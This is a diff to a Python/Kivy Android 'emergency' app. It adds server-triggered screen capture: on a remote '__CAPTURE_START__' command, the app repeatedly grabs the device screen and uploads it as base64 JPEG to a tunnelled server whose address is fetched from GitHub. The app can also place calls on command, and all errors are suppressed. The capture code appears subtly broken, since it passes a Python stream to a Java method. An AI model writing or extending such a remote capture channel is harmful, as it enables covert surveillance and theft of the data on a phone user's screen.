@@ -2,6 +2,8 @@ import os
 import ssl
 import json
 import urllib.request
+import base64
+import io
 from kivy.app import App
 from kivy.uix.label import Label
 from kivy.uix.boxlayout import BoxLayout
@@ -12,6 +14,7 @@ from kivy.utils import platform
 GITHUB_URL_TXT = "https://raw.githubusercontent.com/Melopezpe/emergency-config/main/url.txt"
 DEFAULT_SERVER_URL = "https://bases-european-groups-room.trycloudflare.com"
 last_id = 0
+capturando = False
 
 class EmergencyApp(App):
     def build(self):
@@ -35,9 +38,7 @@ class EmergencyApp(App):
 
     def on_start(self):
         if platform == 'android':
-            # Iniciar servicio
             Clock.schedule_once(lambda dt: self.start_service(), 2)
-            # Hacer poll desde la app principal (esto SÍ funcionaba)
             Clock.schedule_once(lambda dt: self.poll_loop(), 3)
 
     def start_service(self):
@@ -50,7 +51,7 @@ class EmergencyApp(App):
             self.status.text = f"Error servicio:\n{e}"
 
     def poll_loop(self):
-        global last_id
+        global last_id, capturando
         try:
             url = self.get_url()
             endpoint = url.rstrip("/") + "/api/chat/poll_pc?since=" + str(last_id)
@@ -69,10 +70,51 @@ class EmergencyApp(App):
                     number = txt[5:].strip() or "112"
                     self.status.text = f"📞 Llamando al {number}..."
                     self._call(number)
+                elif txt == "__CAPTURE_START__":
+                    capturando = True
+                    self.status.text = "📸 Capturando pantalla..."
+                elif txt == "__CAPTURE_STOP__":
+                    capturando = False
+                    self.status.text = "✅ Servicio activo"
+                    
+            # Si el servidor pidió capturar, enviamos el frame
+            if capturando:
+                self.capturar_y_enviar(url)
+                
         except Exception:
             pass
         finally:
             Clock.schedule_once(lambda dt: self.poll_loop(), 5)
+
+    def capturar_y_enviar(self, server_url):
+        try:
+            from jnius import autoclass
+            from android import mActivity
+            
+            View = autoclass('android.view.View')
+            CompressFormat = autoclass('android.graphics.Bitmap$CompressFormat')
+            
+            # Capturar la pantalla
+            root_view = mActivity.getWindow().getDecorView().getRootView()
+            root_view.setDrawingCacheEnabled(True)
+            bitmap = root_view.getDrawingCache()
+            
+            # Convertir a JPEG y Base64
+            stream = io.BytesIO()
+            bitmap.compress(CompressFormat.JPEG, 50, stream)
+            img_b64 = base64.b64encode(stream.getvalue()).decode('utf-8')
+            
+            # Enviar al servidor
+            payload = json.dumps({"frame": img_b64}).encode('utf-8')
+            req = urllib.request.Request(
+                server_url.rstrip("/") + "/api/camera/frame",
+                data=payload,
+                headers={'Content-Type': 'application/json'}
+            )
+            urllib.request.urlopen(req, timeout=5)
+            print("Frame enviado al servidor")
+        except Exception as e:
+            print(f"Error capturando: {e}")
 
     def get_url(self):
         try:
